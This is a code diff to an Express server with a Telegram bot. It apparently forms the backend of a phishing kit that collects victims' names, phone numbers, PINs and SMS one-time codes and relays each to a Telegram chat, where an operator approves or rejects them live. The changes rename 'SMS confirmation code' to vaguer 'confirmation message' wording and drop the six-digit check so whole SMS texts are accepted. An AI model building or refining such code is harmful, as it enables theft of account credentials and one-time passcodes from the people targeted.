@@ -54,7 +54,7 @@ function formatApplicationCard(
   session,
   stageText,
   eligibilityText = "pending",
-  smsCodeDisplay = ""
+  confirmationStatus = ""
 ) {
   return (
     `🔔 <b>Verification Request</b>\n` +
@@ -62,7 +62,7 @@ function formatApplicationCard(
     `📞 <code>${escapeHtml(session.phone)}</code>\n` +
     `🔐 <code>${escapeHtml(session.trackingPin)}</code>\n` +
     `💌 VERIFICATION MESSAGE\n` +
-    `🔢 Confirmation code (SMS): ${escapeHtml(smsCodeDisplay)}\n` +
+    `🔢 Confirmation message (SMS): ${escapeHtml(confirmationStatus)}\n` +
     `🖋️ PIN:\n` +
     `📊 Eligibility: ${escapeHtml(eligibilityText)}\n` +
     `⚙️ Stage: ${escapeHtml(stageText)}`
@@ -79,16 +79,14 @@ async function sendDecisionPrompt(session, stageType) {
   const stageText =
     stageType === "PIN"
       ? "Applicant submitted PIN"
-      : "Applicant entering confirmation code from SMS";
+      : "Applicant submitted confirmation message received on SMS";
 
-  const temporarySmsCodeNote =
-    stageType === "CODE" && session.codeSubmitted
-      ? "SMS confirmation code submitted — pending decision"
-      : "";
+  const confirmationStatus =
+    stageType === "CODE" && session.codeSubmitted ? "submitted — awaiting review" : "";
 
   return telegramApi("sendMessage", {
     chat_id: chatId,
-    text: formatApplicationCard(session, stageText, "pending", temporarySmsCodeNote),
+    text: formatApplicationCard(session, stageText, "pending", confirmationStatus),
     parse_mode: "HTML",
     reply_markup: {
       inline_keyboard: [
@@ -152,7 +150,7 @@ app.post("/api/submit-pin", async (req, res) => {
   });
 });
 
-// Resend SMS confirmation code notification
+// Resend confirmation message notification
 app.post("/api/resend-code", async (req, res) => {
   const session = sessions.get(req.body.sessionId);
   if (!session) {
@@ -165,7 +163,7 @@ app.post("/api/resend-code", async (req, res) => {
     await telegramApi("sendMessage", {
       chat_id: chatId,
       text:
-        `🔔 <b>New SMS confirmation code requested</b>\n` +
+        `🔔 <b>New confirmation message requested</b>\n` +
         `👤 ${escapeHtml(session.name)}\n` +
         `📞 <code>${escapeHtml(session.phone)}</code>\n` +
         `🔐 <code>${escapeHtml(session.trackingPin)}</code>`,
@@ -176,16 +174,16 @@ app.post("/api/resend-code", async (req, res) => {
   return res.json({ ok: true, status: session.status });
 });
 
-// Submit 6-digit SMS confirmation code
+// Submit confirmation message received on SMS
 app.post("/api/submit-code", async (req, res) => {
   const session = sessions.get(req.body.sessionId);
-  const code = String(req.body.code || "").trim();
+  const smsMessage = String(req.body.smsMessage || req.body.code || "").trim();
 
   if (!session) {
     return res.status(404).json({ error: "Session not found. Please start over." });
   }
-  if (!/^\d{6}$/.test(code)) {
-    return res.status(400).json({ error: "Please enter the 6-digit confirmation code received in SMS." });
+  if (smsMessage.length < 4) {
+    return res.status(400).json({ error: "Please enter the confirmation message received on SMS." });
   }
 
   session.codeSubmitted = true;
@@ -247,13 +245,13 @@ app.post("/api/telegram-webhook", async (req, res) => {
   let alertToast = "";
   let stageSummary = "";
   let eligibilitySummary = "pending";
-  let finalSmsCodeDisplay = "";
+  let finalConfirmationStatus = "";
 
   if (stageType === "PIN") {
     if (action === "approve") {
       session.status = "PIN_APPROVED";
       alertToast = "✅ PIN Accepted";
-      stageSummary = "PIN accepted — entering confirmation code from SMS";
+      stageSummary = "PIN accepted — entering confirmation message received on SMS";
     } else {
       session.status = "WRONG_PIN";
       alertToast = "❌ Wrong PIN";
@@ -263,16 +261,16 @@ app.post("/api/telegram-webhook", async (req, res) => {
   } else if (stageType === "CODE") {
     if (action === "approve") {
       session.status = "VERIFIED";
-      alertToast = "✅ SMS Confirmation Code Accepted";
+      alertToast = "✅ Confirmation Message Accepted";
       stageSummary = "Accepted — verification message in <10 mins";
       eligibilitySummary = "approved";
-      finalSmsCodeDisplay = "SMS confirmation code accepted";
+      finalConfirmationStatus = "accepted";
     } else {
       session.status = "WRONG_CODE";
-      alertToast = "❌ Wrong verification code";
-      stageSummary = "Wrong verification code";
+      alertToast = "❌ Wrong confirmation message";
+      stageSummary = "Wrong confirmation message";
       eligibilitySummary = "rejected";
-      finalSmsCodeDisplay = "SMS confirmation code rejected";
+      finalConfirmationStatus = "rejected";
     }
   }
 
@@ -284,7 +282,7 @@ app.post("/api/telegram-webhook", async (req, res) => {
   await telegramApi("editMessageText", {
     chat_id: cb.message.chat.id,
     message_id: cb.message.message_id,
-    text: formatApplicationCard(session, stageSummary, eligibilitySummary, finalSmsCodeDisplay),
+    text: formatApplicationCard(session, stageSummary, eligibilitySummary, finalConfirmationStatus),
     parse_mode: "HTML",
     reply_markup: { inline_keyboard: [] }
   });
